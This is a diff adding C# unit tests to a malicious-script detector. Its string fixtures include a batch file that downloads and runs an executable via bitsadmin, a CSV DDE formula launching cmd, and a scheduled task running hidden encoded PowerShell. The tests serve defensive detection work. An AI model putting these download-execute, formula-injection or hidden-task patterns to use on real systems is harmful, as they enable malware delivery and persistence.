@@ -22,6 +22,22 @@ public class ScriptDetectionTests
     }
 
     [Fact]
+    public void Inspect_BatchRunningDownloadToQuotedPath_IsDownloadExecute()
+    {
+        var analysis = InspectText("fetch.cmd", "@echo off\r\nbitsadmin /transfer j /download http://203.0.113.7/p/a.exe \"C:\\Public Files\\a.exe\"\r\n\"C:\\Public Files\\a.exe\" /quiet\r\n");
+
+        Assert.Contains("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
+    public void Inspect_BatchRunningAnotherFileWithSamePrefix_IsNotDownloadExecute()
+    {
+        var analysis = InspectText("fetch.cmd", "@echo off\r\nbitsadmin /transfer j /download http://203.0.113.7/p/a.exe %PUBLIC%\\a.exe\r\n%PUBLIC%\\a.exe.old\r\n");
+
+        Assert.DoesNotContain("Script.DownloadExecute", analysis.Assessment!.Codes);
+    }
+
+    [Fact]
     public void Inspect_ScriptParsingDownloadedTextWithRegex_IsNotDownloadExecute()
     {
         var analysis = InspectText("check-version.js", "var x = new ActiveXObject(\"MSXML2.XMLHTTP\");\r\nx.open(\"GET\", \"http://203.0.113.7/p/version.txt\", false);\r\nx.send();\r\nvar m = /version=(\\d+)/.exec(x.responseText);\r\nWScript.Echo(m ? m[1] : \"unknown\");\r\n");
@@ -123,6 +139,16 @@ public class ScriptDetectionTests
         Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
     }
 
+    [Theory]
+    [InlineData("reassigned.ps1", "$s = [char[]](65,66,67) -join ''\r\n$s = 'Write-Host'\r\n& $s hi\r\n")]
+    [InlineData("label.vbs", "s = Chr(65) & Chr(66) & Chr(67)\r\nx = \"prefix\" & s\r\nWScript.Echo x\r\n")]
+    public void Inspect_AssembledStringThatIsNotRun_IsNotObfuscatedExecution(string name, string content)
+    {
+        var assessment = InspectText(name, content).Assessment!;
+
+        Assert.DoesNotContain("Script.ObfuscatedExecution", assessment.Codes);
+    }
+
     [Fact]
     public void Inspect_ModuleUsingCharacterArraysAndReverse_IsNotObfuscatedExecution()
     {
@@ -180,6 +206,14 @@ public class ScriptDetectionTests
     }
 
     [Fact]
+    public void Inspect_CsvWithFormulaTextInsideQuotedCell_IsNotCommandFormula()
+    {
+        var assessment = InspectText("notes.csv", "Name,Note\r\nBob,\"text,=cmd|' /C notepad'!A0\"\r\n").Assessment!;
+
+        Assert.DoesNotContain("Csv.DdeFormula", assessment.Codes);
+    }
+
+    [Fact]
     public void Inspect_CsvWithArithmeticFormulas_IsAllowed()
     {
         var assessment = InspectText("totals.csv", "Item,Qty,Total\r\nA,2,=B2*3\r\nB,-4,=SUM(B2:B3)\r\n").Assessment!;
@@ -195,6 +229,22 @@ public class ScriptDetectionTests
 
         Assert.Contains("Task.ScriptLaunch", assessment.Codes);
         Assert.NotEqual(AssessmentDecision.Allow, assessment.Decision);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskActionWithId_IsJudged()
+    {
+        var assessment = InspectText("Updater.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Actions Context=\"Author\"><Exec id=\"Action1\"><Command>powershell.exe</Command><Arguments>-W Hidden -Enc SQBFAFgA</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.Contains("Task.ScriptLaunch", assessment.Codes);
+    }
+
+    [Fact]
+    public void Inspect_ScheduledTaskWithSeparateShellAndProxyActions_IsNotScriptLaunch()
+    {
+        var assessment = InspectText("Backup.xml", "<?xml version=\"1.0\"?>\r\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\r\n<Actions Context=\"Author\"><Exec><Command>cmd.exe</Command><Arguments>/c backup.exe</Arguments></Exec><Exec><Command>backup.exe</Command><Arguments>--proxy https://proxy.example.com</Arguments></Exec></Actions>\r\n</Task>\r\n").Assessment!;
+
+        Assert.DoesNotContain("Task.ScriptLaunch", assessment.Codes);
     }
 
     [Fact]
